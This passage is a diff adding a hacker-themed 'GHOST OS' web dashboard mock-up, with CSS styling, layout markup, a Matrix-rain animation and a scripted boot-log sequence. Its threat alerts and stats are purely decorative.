@@ -1,0 +1,1610 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>GHOST OS</title>
+<link rel="preconnect" href="https://fonts.googleapis.com">
+<link href="https://fonts.googleapis.com/css2?family=Share+Tech+Mono&family=Orbitron:wght@400;700;900&family=VT323&display=swap" rel="stylesheet">
+<style>
+:root {
+  --g: #00ff41;
+  --g2: #00cc33;
+  --g3: #003d10;
+  --b: #000a00;
+  --b2: #000f00;
+  --b3: #001500;
+  --c: #0ff;
+  --r: #ff3333;
+  --y: #ffff00;
+  --p: #ff00ff;
+  --o: #ff8800;
+  --dim: rgba(0,255,65,0.12);
+  --dim2: rgba(0,255,65,0.06);
+  --border: rgba(0,255,65,0.35);
+  --border2: rgba(0,255,65,0.15);
+  --glow: 0 0 10px rgba(0,255,65,0.5), 0 0 20px rgba(0,255,65,0.2);
+  --glow-c: 0 0 10px rgba(0,255,255,0.5);
+  --glow-r: 0 0 10px rgba(255,51,51,0.6);
+  --font: 'Share Tech Mono', monospace;
+  --font2: 'Orbitron', monospace;
+  --font3: 'VT323', monospace;
+}
+*, *::before, *::after { margin:0; padding:0; box-sizing:border-box; }
+
+html, body {
+  width:100%; height:100%;
+  background: var(--b);
+  color: var(--g);
+  font-family: var(--font);
+  overflow: hidden;
+  cursor: crosshair;
+}
+
+/* ── Scanlines overlay ── */
+body::before {
+  content:'';
+  position:fixed; inset:0; z-index:9999;
+  pointer-events:none;
+  background: repeating-linear-gradient(
+    0deg,
+    transparent,
+    transparent 2px,
+    rgba(0,0,0,0.07) 2px,
+    rgba(0,0,0,0.07) 4px
+  );
+}
+/* CRT flicker */
+body::after {
+  content:'';
+  position:fixed; inset:0; z-index:9998;
+  pointer-events:none;
+  background: radial-gradient(ellipse at center, transparent 60%, rgba(0,0,0,0.55) 100%);
+  animation: flicker 8s infinite;
+}
+@keyframes flicker {
+  0%,98%,100%{opacity:1} 99%{opacity:0.92}
+}
+
+/* ── Layout ── */
+.os-root {
+  display:grid;
+  grid-template-rows: 36px 1fr 28px;
+  grid-template-columns: 220px 1fr 220px;
+  height:100vh;
+  gap:0;
+}
+
+/* ── Top bar ── */
+.topbar {
+  grid-column: 1/-1;
+  display:flex; align-items:center; justify-content:space-between;
+  padding:0 16px;
+  background: linear-gradient(90deg, rgba(0,255,65,0.08), rgba(0,255,65,0.04), rgba(0,255,65,0.08));
+  border-bottom:1px solid var(--border);
+  z-index:100;
+}
+.tb-left { display:flex; align-items:center; gap:14px; }
+.tb-logo {
+  font-family: var(--font2); font-size:13px; font-weight:900;
+  letter-spacing:0.2em; color:var(--g);
+  text-shadow: var(--glow);
+}
+.tb-logo span { color:var(--c); text-shadow:var(--glow-c); }
+.tb-sep { color:var(--border); }
+.tb-status {
+  font-size:11px; letter-spacing:0.1em;
+  display:flex; align-items:center; gap:6px; color:var(--g2);
+}
+.dot { width:6px; height:6px; border-radius:50%; background:var(--g); box-shadow:var(--glow); animation:pulse 1.5s infinite; }
+.dot.red { background:var(--r); box-shadow:var(--glow-r); }
+.dot.yellow { background:var(--y); box-shadow:0 0 8px var(--y); }
+@keyframes pulse { 0%,100%{opacity:1} 50%{opacity:0.4} }
+.tb-center {
+  position:absolute; left:50%; transform:translateX(-50%);
+  font-family:var(--font2); font-size:10px; letter-spacing:0.3em;
+  color:rgba(0,255,65,0.5);
+}
+.tb-right { display:flex; align-items:center; gap:14px; font-size:11px; letter-spacing:0.08em; }
+.tb-time { color:var(--c); text-shadow:var(--glow-c); }
+.tb-user { color:var(--y); }
+
+/* ── Side panels ── */
+.side-left, .side-right {
+  border-right:1px solid var(--border2);
+  background: linear-gradient(180deg, rgba(0,20,5,0.9), rgba(0,10,0,0.95));
+  display:flex; flex-direction:column; overflow:hidden;
+}
+.side-right { border-right:none; border-left:1px solid var(--border2); }
+
+.panel-title {
+  padding:6px 10px;
+  font-family:var(--font2); font-size:9px; letter-spacing:0.2em;
+  color:var(--g2); text-transform:uppercase;
+  border-bottom:1px solid var(--border2);
+  background:var(--dim2);
+  display:flex; align-items:center; justify-content:space-between;
+}
+.panel-title .badge {
+  background:rgba(0,255,65,0.1); border:1px solid var(--border2);
+  padding:1px 6px; border-radius:2px; font-size:8px; color:var(--g);
+}
+
+/* ── Sys stats panel ── */
+.stat-block { padding:8px 10px; border-bottom:1px solid var(--border2); }
+.stat-label { font-size:10px; letter-spacing:0.1em; color:var(--g2); margin-bottom:4px; }
+.stat-bar-wrap { height:10px; background:rgba(0,255,65,0.07); border:1px solid var(--border2); border-radius:1px; overflow:hidden; margin-bottom:2px; }
+.stat-bar { height:100%; background:linear-gradient(90deg, var(--g2), var(--g)); box-shadow:inset 0 0 8px rgba(0,255,65,0.4); transition:width 0.5s; }
+.stat-bar.warn { background:linear-gradient(90deg, var(--o), var(--y)); }
+.stat-bar.crit { background:linear-gradient(90deg, var(--r), #ff6600); }
+.stat-val { font-size:10px; color:var(--g); text-align:right; }
+.stat-num { font-family:var(--font3); font-size:16px; color:var(--g); line-height:1; }
+
+.netgraph { padding:6px 10px; }
+.netgraph canvas { width:100%; height:50px; }
+
+/* Process list */
+.proc-list { padding:4px 0; flex:1; overflow-y:auto; }
+.proc-list::-webkit-scrollbar { width:3px; }
+.proc-list::-webkit-scrollbar-thumb { background:var(--border); }
+.proc-item {
+  display:grid; grid-template-columns:1fr auto auto;
+  gap:4px; padding:2px 10px;
+  font-size:10px; letter-spacing:0.05em;
+  border-bottom:1px solid rgba(0,255,65,0.04);
+  transition:background 0.15s;
+}
+.proc-item:hover { background:var(--dim2); }
+.proc-name { color:var(--g); overflow:hidden; text-overflow:ellipsis; white-space:nowrap; }
+.proc-pid { color:var(--g2); font-size:9px; }
+.proc-cpu { color:var(--c); font-size:9px; }
+.proc-item.hot .proc-name { color:var(--r); }
+.proc-item.hot .proc-cpu { color:var(--r); text-shadow:var(--glow-r); }
+
+/* File tree */
+.filetree { padding:4px 0; flex:1; overflow-y:auto; font-size:11px; }
+.filetree::-webkit-scrollbar { width:3px; }
+.filetree::-webkit-scrollbar-thumb { background:var(--border); }
+.ft-item {
+  padding:2px 10px; cursor:pointer; display:flex; align-items:center; gap:6px;
+  transition:background 0.15s; white-space:nowrap; overflow:hidden;
+}
+.ft-item:hover { background:var(--dim); }
+.ft-item.selected { background:rgba(0,255,65,0.12); border-left:2px solid var(--g); }
+.ft-dir { color:var(--c); }
+.ft-file { color:var(--g2); }
+.ft-exe { color:var(--y); }
+.ft-sys { color:var(--r); }
+.ft-icon { width:12px; flex-shrink:0; text-align:center; }
+.ft-indent { padding-left:20px; }
+.ft-indent2 { padding-left:36px; }
+
+/* Connections panel */
+.conn-list { padding:4px 0; flex:1; overflow-y:auto; font-size:10px; }
+.conn-list::-webkit-scrollbar { width:3px; }
+.conn-list::-webkit-scrollbar-thumb { background:var(--border); }
+.conn-item { padding:3px 10px; border-bottom:1px solid rgba(0,255,65,0.05); display:flex; flex-direction:column; gap:1px; }
+.conn-item:hover { background:var(--dim2); }
+.conn-ip { color:var(--c); letter-spacing:0.08em; }
+.conn-meta { color:var(--g2); font-size:9px; letter-spacing:0.05em; }
+.conn-status { font-size:9px; }
+.cs-open { color:var(--g); } .cs-close { color:var(--r); } .cs-wait { color:var(--y); }
+
+/* ── Center area ── */
+.center-area {
+  display:grid;
+  grid-template-rows: 32px 1fr 200px;
+  overflow:hidden;
+  background:var(--b2);
+}
+
+/* ── Tab bar ── */
+.tabbar {
+  display:flex; align-items:stretch;
+  border-bottom:1px solid var(--border);
+  background:rgba(0,10,0,0.9);
+  overflow-x:auto; overflow-y:hidden;
+}
+.tabbar::-webkit-scrollbar { height:0; }
+.tab-btn {
+  display:flex; align-items:center; gap:6px;
+  padding:0 14px; font-size:10px; letter-spacing:0.1em;
+  color:var(--g2); background:transparent;
+  border:none; border-right:1px solid var(--border2);
+  cursor:pointer; white-space:nowrap;
+  font-family:var(--font); text-transform:uppercase;
+  transition:all 0.2s; position:relative; min-width:100px;
+}
+.tab-btn::after {
+  content:''; position:absolute; bottom:0; left:0; right:0;
+  height:2px; background:var(--g); transform:scaleX(0); transition:transform 0.2s;
+  box-shadow:var(--glow);
+}
+.tab-btn:hover { color:var(--g); background:var(--dim2); }
+.tab-btn.active { color:var(--g); background:var(--dim); }
+.tab-btn.active::after { transform:scaleX(1); }
+.tab-icon { font-size:12px; }
+.tab-btn.alert { color:var(--r); animation:redpulse 1s infinite; }
+@keyframes redpulse { 0%,100%{color:var(--r)} 50%{color:#ff8888} }
+
+/* ── Main content panels ── */
+.panel-view { flex:1; overflow:hidden; display:none; }
+.panel-view.active { display:flex; flex-direction:column; }
+
+/* ── TERMINAL ── */
+.terminal {
+  flex:1; padding:12px 16px; overflow-y:auto; font-size:13px;
+  line-height:1.7; letter-spacing:0.03em;
+  background: repeating-linear-gradient(0deg, rgba(0,255,65,0.015) 0px, rgba(0,255,65,0.015) 1px, transparent 1px, transparent 20px);
+}
+.terminal::-webkit-scrollbar { width:4px; }
+.terminal::-webkit-scrollbar-thumb { background:var(--border); }
+.t-line { word-break:break-all; }
+.t-prompt { color:var(--c); }
+.t-cmd { color:var(--g); }
+.t-out { color:var(--g2); }
+.t-err { color:var(--r); }
+.t-warn { color:var(--y); }
+.t-suc { color:var(--g); text-shadow:var(--glow); }
+.t-hi { color:var(--p); }
+.t-dim { color:rgba(0,255,65,0.3); }
+
+.term-input-row {
+  display:flex; align-items:center; padding:8px 16px;
+  border-top:1px solid var(--border2); background:rgba(0,5,0,0.8);
+  gap:8px;
+}
+.term-prompt-label { color:var(--c); font-size:13px; flex-shrink:0; }
+.term-input {
+  flex:1; background:transparent; border:none; outline:none;
+  color:var(--g); font-family:var(--font); font-size:13px;
+  caret-color:var(--g);
+}
+
+/* ── NETWORK MAP ── */
+.netmap-wrap {
+  flex:1; position:relative; overflow:hidden;
+}
+.netmap-wrap canvas { width:100%; height:100%; }
+.netmap-legend {
+  position:absolute; bottom:12px; left:12px;
+  background:rgba(0,10,0,0.85); border:1px solid var(--border2);
+  padding:8px 12px; font-size:10px; display:flex; flex-direction:column; gap:4px;
+}
+.nl-item { display:flex; align-items:center; gap:6px; }
+.nl-dot { width:8px; height:8px; border-radius:50%; }
+
+/* ── SYSTEM MONITOR ── */
+.sysmon { flex:1; display:grid; grid-template-columns:1fr 1fr; gap:1px; background:var(--border2); overflow:hidden; }
+.mon-panel { background:var(--b2); padding:12px; display:flex; flex-direction:column; gap:8px; overflow:hidden; }
+.mon-title { font-family:var(--font2); font-size:9px; letter-spacing:0.2em; color:var(--g2); padding-bottom:6px; border-bottom:1px solid var(--border2); }
+.mon-canvas-wrap { flex:1; min-height:0; }
+.mon-canvas-wrap canvas { width:100%; height:100%; }
+.mon-stat-grid { display:grid; grid-template-columns:1fr 1fr 1fr; gap:6px; }
+.mon-stat { background:var(--dim2); border:1px solid var(--border2); padding:6px; text-align:center; }
+.msv { font-family:var(--font3); font-size:22px; color:var(--g); line-height:1; }
+.msk { font-size:9px; color:var(--g2); letter-spacing:0.1em; margin-top:2px; }
+
+/* ── PAYLOAD / CODE VIEW ── */
+.code-view { flex:1; display:grid; grid-template-columns:200px 1fr; overflow:hidden; }
+.code-filetab {
+  border-right:1px solid var(--border2); background:rgba(0,5,0,0.9);
+  overflow-y:auto; font-size:10px;
+}
+.code-filetab::-webkit-scrollbar { width:3px; }
+.code-filetab::-webkit-scrollbar-thumb { background:var(--border); }
+.cft-item {
+  padding:5px 10px; cursor:pointer; border-bottom:1px solid rgba(0,255,65,0.04);
+  display:flex; align-items:center; gap:6px; transition:background 0.15s;
+  color:var(--g2); letter-spacing:0.05em;
+}
+.cft-item:hover { background:var(--dim2); }
+.cft-item.active { background:var(--dim); color:var(--g); border-left:2px solid var(--g); }
+.cft-ext { font-size:9px; color:var(--g2); padding:0px 4px; background:rgba(0,255,65,0.08); border-radius:2px; margin-left:auto; }
+.code-editor { overflow-y:auto; padding:12px 16px; font-size:12px; line-height:1.8; letter-spacing:0.03em; }
+.code-editor::-webkit-scrollbar { width:4px; }
+.code-editor::-webkit-scrollbar-thumb { background:var(--border); }
+.ln { color:rgba(0,255,65,0.2); margin-right:16px; user-select:none; }
+.kw { color:var(--p); } .fn { color:var(--c); } .str { color:var(--y); }
+.cm { color:rgba(0,255,65,0.35); } .num { color:var(--o); } .op { color:var(--g2); }
+.var2 { color:var(--g); }
+
+/* ── LOG STREAM ── */
+.logstream { flex:1; overflow-y:auto; padding:8px 12px; font-size:11px; line-height:1.6; }
+.logstream::-webkit-scrollbar { width:4px; }
+.logstream::-webkit-scrollbar-thumb { background:var(--border); }
+.log-entry { display:flex; gap:10px; padding:2px 0; border-bottom:1px solid rgba(0,255,65,0.04); }
+.log-time { color:rgba(0,255,65,0.3); flex-shrink:0; }
+.log-lvl { flex-shrink:0; width:40px; text-align:center; font-size:9px; padding:1px 4px; border-radius:2px; }
+.lvl-info { color:var(--c); border:1px solid rgba(0,255,255,0.3); }
+.lvl-warn { color:var(--y); border:1px solid rgba(255,255,0,0.3); }
+.lvl-err  { color:var(--r); border:1px solid rgba(255,51,51,0.3); }
+.lvl-suc  { color:var(--g); border:1px solid rgba(0,255,65,0.3); }
+.log-src  { color:var(--p); flex-shrink:0; min-width:100px; }
+.log-msg  { color:var(--g2); }
+.log-msg .hi { color:var(--g); }
+
+/* ── CRYPTO ── */
+.crypto-view { flex:1; display:grid; grid-template-columns:1fr 1fr; grid-template-rows:1fr 1fr; gap:1px; background:var(--border2); overflow:hidden; }
+.crypto-panel { background:var(--b2); padding:12px; display:flex; flex-direction:column; gap:8px; overflow:hidden; }
+.crypto-header { display:flex; justify-content:space-between; align-items:flex-end; }
+.crypto-coin { font-family:var(--font2); font-size:11px; letter-spacing:0.15em; color:var(--g2); }
+.crypto-price { font-family:var(--font3); font-size:28px; color:var(--g); line-height:1; text-shadow:var(--glow); }
+.crypto-change { font-size:10px; }
+.crypto-change.up { color:var(--g); } .crypto-change.dn { color:var(--r); }
+.crypto-canvas-wrap { flex:1; min-height:0; }
+.crypto-canvas-wrap canvas { width:100%; height:100%; }
+
+/* ── Bottom terminal strip ── */
+.bottom-strip {
+  border-top:1px solid var(--border);
+  background:rgba(0,5,0,0.95);
+  display:flex; flex-direction:column; overflow:hidden;
+}
+.bs-tabs { display:flex; border-bottom:1px solid var(--border2); }
+.bs-tab {
+  padding:4px 14px; font-size:10px; letter-spacing:0.1em;
+  color:var(--g2); cursor:pointer; border-right:1px solid var(--border2);
+  transition:all 0.2s; position:relative;
+}
+.bs-tab.active { color:var(--g); background:var(--dim2); }
+.bs-tab.active::after {
+  content:''; position:absolute; bottom:0; left:0; right:0; height:1px; background:var(--g);
+}
+.bs-content { flex:1; overflow-y:auto; padding:4px 12px; font-size:11px; line-height:1.6; }
+.bs-content::-webkit-scrollbar { width:3px; }
+.bs-content::-webkit-scrollbar-thumb { background:var(--border); }
+.bs-panel { display:none; }
+.bs-panel.active { display:block; }
+
+/* ── Statusbar ── */
+.statusbar {
+  grid-column:1/-1;
+  display:flex; align-items:center; justify-content:space-between;
+  padding:0 12px; font-size:10px; letter-spacing:0.08em;
+  background:rgba(0,255,65,0.06); border-top:1px solid var(--border);
+  color:var(--g2);
+}
+.sb-left, .sb-right { display:flex; align-items:center; gap:16px; }
+.sb-item { display:flex; align-items:center; gap:5px; }
+.sb-key { color:rgba(0,255,65,0.4); }
+.sb-val { color:var(--g); }
+.sb-alert { color:var(--r); text-shadow:var(--glow-r); animation:pulse 0.8s infinite; }
+.progress-mini { width:60px; height:4px; background:rgba(0,255,65,0.1); border-radius:2px; overflow:hidden; }
+.pm-fill { height:100%; background:var(--g); border-radius:2px; transition:width 0.5s; }
+
+/* ── Glitch text effect ── */
+.glitch { position:relative; }
+.glitch::before,.glitch::after {
+  content:attr(data-text); position:absolute; top:0; left:0;
+  width:100%; height:100%; opacity:0.7;
+}
+.glitch::before { color:var(--r); clip:rect(0,900px,0,0); animation:glitch1 3s infinite; }
+.glitch::after { color:var(--c); clip:rect(0,900px,0,0); animation:glitch2 3s infinite; }
+@keyframes glitch1 {
+  0%{clip:rect(42px,9999px,44px,0);transform:translate(-2px)} 5%{clip:rect(12px,9999px,59px,0)} 10%{clip:rect(70px,9999px,71px,0);transform:translate(2px)} 95%,100%{clip:rect(0,0,0,0)}
+}
+@keyframes glitch2 {
+  0%{clip:rect(65px,9999px,100px,0);transform:translate(2px)} 5%{clip:rect(25px,9999px,30px,0)} 10%{clip:rect(54px,9999px,70px,0);transform:translate(-2px)} 95%,100%{clip:rect(0,0,0,0)}
+}
+
+/* ── Boot screen ── */
+#boot {
+  position:fixed; inset:0; z-index:9000;
+  background:#000; display:flex; flex-direction:column;
+  align-items:center; justify-content:center;
+  font-family:var(--font3); color:var(--g);
+  transition:opacity 0.8s ease;
+}
+#boot.off { opacity:0; pointer-events:none; }
+.boot-logo {
+  font-family:var(--font2); font-size:clamp(24px,5vw,48px); font-weight:900;
+  letter-spacing:0.3em; color:var(--g); text-shadow:var(--glow);
+  margin-bottom:24px;
+}
+.boot-log { font-size:14px; line-height:1.8; text-align:left; max-width:640px; width:100%; color:var(--g2); }
+.boot-log span { color:var(--g); }
+.boot-bar-wrap { width:400px; height:3px; background:rgba(0,255,65,0.1); margin-top:20px; }
+.boot-bar { height:100%; width:0%; background:var(--g); box-shadow:var(--glow); animation:bootbar 2s ease forwards; }
+@keyframes bootbar { to{width:100%} }
+
+/* ascii art */
+.ascii { font-size:10px; line-height:1.2; color:var(--g); text-shadow:var(--glow); margin-bottom:16px; white-space:pre; }
+
+/* Matrix rain canvas */
+#matrix-bg {
+  position:fixed; inset:0; z-index:0; opacity:0.06; pointer-events:none;
+}
+
+/* Scrollbars */
+::-webkit-scrollbar { width:4px; height:4px; }
+::-webkit-scrollbar-track { background:transparent; }
+::-webkit-scrollbar-thumb { background:var(--border); border-radius:2px; }
+</style>
+</head>
+<body>
+
+<!-- Matrix rain background -->
+<canvas id="matrix-bg"></canvas>
+
+<!-- Boot screen -->
+<div id="boot">
+  <pre class="ascii">
+  ██████╗ ██╗  ██╗ ██████╗ ███████╗████████╗     ██████╗ ███████╗
+ ██╔════╝ ██║  ██║██╔═══██╗██╔════╝╚══██╔══╝    ██╔═══██╗██╔════╝
+ ██║  ███╗███████║██║   ██║███████╗   ██║       ██║   ██║███████╗
+ ██║   ██║██╔══██║██║   ██║╚════██║   ██║       ██║   ██║╚════██║
+ ╚██████╔╝██║  ██║╚██████╔╝███████║   ██║       ╚██████╔╝███████║
+  ╚═════╝ ╚═╝  ╚═╝ ╚═════╝ ╚══════╝   ╚═╝        ╚═════╝ ╚══════╝</pre>
+  <div class="boot-logo">GHOST_OS <span style="color:var(--c)">v4.2.1</span></div>
+  <div class="boot-log" id="boot-log"></div>
+  <div class="boot-bar-wrap"><div class="boot-bar"></div></div>
+</div>
+
+<div class="os-root">
+  <!-- TOP BAR -->
+  <div class="topbar">
+    <div class="tb-left">
+      <span class="tb-logo">GHOST_<span>OS</span></span>
+      <span class="tb-sep">|</span>
+      <div class="tb-status"><div class="dot"></div> SECURE CONNECTION</div>
+      <span class="tb-sep">|</span>
+      <div class="tb-status"><div class="dot red"></div> <span id="threat-count">3</span> THREATS DETECTED</div>
+      <span class="tb-sep">|</span>
+      <div class="tb-status"><div class="dot yellow"></div> ENCRYPTION ACTIVE</div>
+    </div>
+    <div class="tb-right">
+      <span>USER: <span class="tb-user">TK D3V@ghost</span></span>
+      <span class="tb-time" id="tb-clock">--:--:--</span>
+      <span>IPv4: <span class="tb-user">10.0.0.1</span></span>
+    </div>
+  </div>
+
+  <!-- LEFT PANEL -->
+  <div class="side-left">
+    <div class="panel-title">System Resources <span class="badge">LIVE</span></div>
+
+    <div class="stat-block">
+      <div class="stat-label">CPU USAGE — <span id="cpu-pct">0</span>%</div>
+      <div class="stat-bar-wrap"><div class="stat-bar" id="cpu-bar" style="width:0%"></div></div>
+      <div class="stat-num" id="cpu-num">0.00 GHz</div>
+    </div>
+
+    <div class="stat-block">
+      <div class="stat-label">MEMORY — <span id="mem-pct">0</span>%</div>
+      <div class="stat-bar-wrap"><div class="stat-bar warn" id="mem-bar" style="width:0%"></div></div>
+      <div class="stat-num" id="mem-num">0 / 32 GB</div>
+    </div>
+
+    <div class="stat-block">
+      <div class="stat-label">DISK I/O</div>
+      <div class="stat-bar-wrap"><div class="stat-bar" id="disk-bar" style="width:0%"></div></div>
+      <div class="stat-num" id="disk-num">0 MB/s</div>
+    </div>
+
+    <div class="stat-block">
+      <div class="stat-label">NET ↑↓ THROUGHPUT</div>
+      <div style="display:flex;gap:6px;">
+        <div style="flex:1"><div class="stat-bar-wrap"><div class="stat-bar" id="net-up-bar" style="width:0%"></div></div></div>
+        <div style="flex:1"><div class="stat-bar-wrap"><div class="stat-bar warn" id="net-dn-bar" style="width:0%"></div></div></div>
+      </div>
+      <div class="stat-num" id="net-num">↑0 ↓0 KB/s</div>
+    </div>
+
+    <div class="stat-block">
+      <div class="stat-label">GPU TEMP</div>
+      <div class="stat-bar-wrap"><div class="stat-bar crit" id="gpu-bar" style="width:0%"></div></div>
+      <div class="stat-num" id="gpu-num">0°C</div>
+    </div>
+
+    <div class="netgraph">
+      <div class="stat-label">NET GRAPH</div>
+      <canvas id="netgraph-canvas" height="50"></canvas>
+    </div>
+
+    <div class="panel-title">Active Processes</div>
+    <div class="proc-list" id="proc-list"></div>
+  </div>
+
+  <!-- CENTER -->
+  <div class="center-area">
+    <!-- Tabs -->
+    <div class="tabbar">
+      <div class="tab-btn active" data-tab="terminal"><span class="tab-icon">❯</span> Terminal</div>
+      <div class="tab-btn" data-tab="netmap"><span class="tab-icon">◎</span> Net Map</div>
+      <div class="tab-btn" data-tab="sysmon"><span class="tab-icon">▰</span> Sys Monitor</div>
+      <div class="tab-btn" data-tab="payload"><span class="tab-icon">⌨</span> Payload</div>
+      <div class="tab-btn alert" data-tab="logs"><span class="tab-icon">⚠</span> Intrusion Log</div>
+      <div class="tab-btn" data-tab="crypto"><span class="tab-icon">◈</span> Crypto</div>
+    </div>
+
+    <!-- Panel: Terminal -->
+    <div class="panel-view active" id="tab-terminal">
+      <div class="terminal" id="terminal-output"></div>
+      <div class="term-input-row">
+        <span class="term-prompt-label">root@ghost:~$</span>
+        <input class="term-input" id="term-input" type="text" autocomplete="off" spellcheck="false" placeholder="type a command...">
+      </div>
+    </div>
+
+    <!-- Panel: Network Map -->
+    <div class="panel-view" id="tab-netmap">
+      <div class="netmap-wrap">
+        <canvas id="netmap-canvas"></canvas>
+        <div class="netmap-legend">
+          <div class="nl-item"><div class="nl-dot" style="background:var(--g)"></div><span>Host (secure)</span></div>
+          <div class="nl-item"><div class="nl-dot" style="background:var(--c)"></div><span>Gateway</span></div>
+          <div class="nl-item"><div class="nl-dot" style="background:var(--y)"></div><span>External node</span></div>
+          <div class="nl-item"><div class="nl-dot" style="background:var(--r)"></div><span>Threat / anomaly</span></div>
+          <div class="nl-item"><div class="nl-dot" style="background:var(--p)"></div><span>VPN relay</span></div>
+        </div>
+      </div>
+    </div>
+
+    <!-- Panel: System Monitor -->
+    <div class="panel-view" id="tab-sysmon">
+      <div class="sysmon">
+        <div class="mon-panel">
+          <div class="mon-title">CPU CORE ACTIVITY</div>
+          <div class="mon-canvas-wrap"><canvas id="cpu-chart"></canvas></div>
+          <div class="mon-stat-grid">
+            <div class="mon-stat"><div class="msv" id="m-cores">16</div><div class="msk">CORES</div></div>
+            <div class="mon-stat"><div class="msv" id="m-threads">32</div><div class="msk">THREADS</div></div>
+            <div class="mon-stat"><div class="msv" id="m-freq">4.8</div><div class="msk">GHz</div></div>
+          </div>
+        </div>
+        <div class="mon-panel">
+          <div class="mon-title">MEMORY MAP</div>
+          <div class="mon-canvas-wrap"><canvas id="mem-chart"></canvas></div>
+          <div class="mon-stat-grid">
+            <div class="mon-stat"><div class="msv" id="m-used">18.4</div><div class="msk">GB USED</div></div>
+            <div class="mon-stat"><div class="msv" id="m-free">13.6</div><div class="msk">GB FREE</div></div>
+            <div class="mon-stat"><div class="msv" id="m-swap">2.1</div><div class="msk">SWAP</div></div>
+          </div>
+        </div>
+        <div class="mon-panel">
+          <div class="mon-title">NETWORK THROUGHPUT</div>
+          <div class="mon-canvas-wrap"><canvas id="net-chart"></canvas></div>
+          <div class="mon-stat-grid">
+            <div class="mon-stat"><div class="msv" id="m-rx">0</div><div class="msk">RX MB/s</div></div>
+            <div class="mon-stat"><div class="msv" id="m-tx">0</div><div class="msk">TX MB/s</div></div>
+            <div class="mon-stat"><div class="msv">TLS</div><div class="msk">PROTO</div></div>
+          </div>
+        </div>
+        <div class="mon-panel">
+          <div class="mon-title">DISK I/O</div>
+          <div class="mon-canvas-wrap"><canvas id="disk-chart"></canvas></div>
+          <div class="mon-stat-grid">
+            <div class="mon-stat"><div class="msv" id="m-read">0</div><div class="msk">READ MB/s</div></div>
+            <div class="mon-stat"><div class="msv" id="m-write">0</div><div class="msk">WRITE MB/s</div></div>
+            <div class="mon-stat"><div class="msv">NVMe</div><div class="msk">TYPE</div></div>
+          </div>
+        </div>
+      </div>
+    </div>
+
+    <!-- Panel: Payload / Code -->
+    <div class="panel-view" id="tab-payload">
+      <div class="code-view">
+        <div class="code-filetab" id="code-filetab"></div>
+        <div class="code-editor" id="code-editor"></div>
+      </div>
+    </div>
+
+    <!-- Panel: Intrusion Log -->
+    <div class="panel-view" id="tab-logs">
+      <div class="logstream" id="logstream"></div>
+    </div>
+
+    <!-- Panel: Crypto -->
+    <div class="panel-view" id="tab-crypto">
+      <div class="crypto-view" id="crypto-grid"></div>
+    </div>
+
+    <!-- Bottom strip -->
+    <div class="bottom-strip">
+      <div class="bs-tabs">
+        <div class="bs-tab active" data-bs="output">OUTPUT</div>
+        <div class="bs-tab" data-bs="debug">DEBUG</div>
+        <div class="bs-tab" data-bs="events">EVENTS</div>
+      </div>
+      <div class="bs-content">
+        <div class="bs-panel active" id="bs-output"></div>
+        <div class="bs-panel" id="bs-debug"></div>
+        <div class="bs-panel" id="bs-events"></div>
+      </div>
+    </div>
+  </div>
+
+  <!-- RIGHT PANEL -->
+  <div class="side-right">
+    <div class="panel-title">File System <span class="badge">/root</span></div>
+    <div class="filetree" id="filetree"></div>
+
+    <div class="panel-title">Active Connections <span class="badge" id="conn-badge">0</span></div>
+    <div class="conn-list" id="conn-list"></div>
+  </div>
+
+  <!-- STATUS BAR -->
+  <div class="statusbar">
+    <div class="sb-left">
+      <div class="sb-item"><span class="sb-key">SESSION</span><span class="sb-val">GH05T-4421-ALPHA</span></div>
+      <div class="sb-item"><span class="sb-key">UPTIME</span><span class="sb-val" id="sb-uptime">00:00:00</span></div>
+      <div class="sb-item"><span class="sb-key">PKTS</span><span class="sb-val" id="sb-pkts">0</span></div>
+      <div class="sb-item sb-alert" id="sb-alert">● INTRUSION DETECTED — SRC: 185.220.101.47</div>
+    </div>
+    <div class="sb-right">
+      <div class="sb-item"><span class="sb-key">ENC</span><span class="sb-val">AES-256-GCM</span></div>
+      <div class="sb-item"><span class="sb-key">VPN</span><span class="sb-val">TOR+WG</span></div>
+      <div class="sb-item"><span class="sb-key">ENTROPY</span>
+        <div class="progress-mini"><div class="pm-fill" id="entropy-bar" style="width:80%"></div></div>
+      </div>
+      <div class="sb-item"><span class="sb-key">BUILD</span><span class="sb-val">4.2.1-rc7</span></div>
+    </div>
+  </div>
+</div>
+
+<script>
+/* ═══════════════════════════════════════ GHOST OS ENGINE ═════════════════════ */
+
+// ── Matrix rain background ─────────────────────────────────────────────────────
+(function(){
+  const c = document.getElementById('matrix-bg');
+  const ctx = c.getContext('2d');
+  let W, H, cols, drops;
+  const chars = 'アイウエオカキクケコサシスセソタチツテトナニヌネノハヒフヘホマミムメモヤユヨラリルレロワヲン0123456789ABCDEF';
+  function resize() {
+    W = c.width = window.innerWidth;
+    H = c.height = window.innerHeight;
+    cols = Math.floor(W / 14);
+    drops = Array(cols).fill(1);
+  }
+  resize(); window.addEventListener('resize', resize);
+  setInterval(() => {
+    ctx.fillStyle = 'rgba(0,0,0,0.05)';
+    ctx.fillRect(0, 0, W, H);
+    ctx.fillStyle = '#00ff41';
+    ctx.font = '12px Share Tech Mono';
+    drops.forEach((y, i) => {
+      ctx.fillText(chars[Math.floor(Math.random() * chars.length)], i * 14, y * 14);
+      if (y * 14 > H && Math.random() > 0.975) drops[i] = 0;
+      else drops[i]++;
+    });
+  }, 40);
+})();
+
+// ── Boot sequence ──────────────────────────────────────────────────────────────
+const bootLines = [
+  '[  0.000] GHOST_OS kernel v4.2.1 booting...',
+  '[  0.124] Initializing secure memory allocator',
+  '[  0.289] Loading crypto modules: AES-256-GCM, ChaCha20, RSA-4096',
+  '[  0.412] Mounting encrypted filesystem /dev/nvme0n1p2',
+  '[  0.689] Starting WireGuard VPN tunnel wg0',
+  '[  0.891] Tor relay established — circuit #847203',
+  '[  1.034] Firewall rules loaded: 2048 entries',
+  '[  1.201] Starting packet capture on eth0',
+  '[  1.455] IDS/IPS engine online — signatures: 48921',
+  '[  1.788] All subsystems operational. Welcome, TK D3V.',
+];
+let bi = 0;
+const bootLog = document.getElementById('boot-log');
+function bootNext() {
+  if (bi < bootLines.length) {
+    const d = document.createElement('div');
+    d.innerHTML = bootLines[bi].replace(/\[.*?\]/g, m => `<span>${m}</span>`);
+    bootLog.appendChild(d);
+    bi++;
+    setTimeout(bootNext, 120 + Math.random() * 80);
+  } else {
+    setTimeout(() => document.getElementById('boot').classList.add('off'), 600);
+  }
+}
+setTimeout(bootNext, 300);
+
+// ── Clock ──────────────────────────────────────────────────────────────────────
+let startTime = Date.now();
+function updateClock() {
+  const now = new Date();
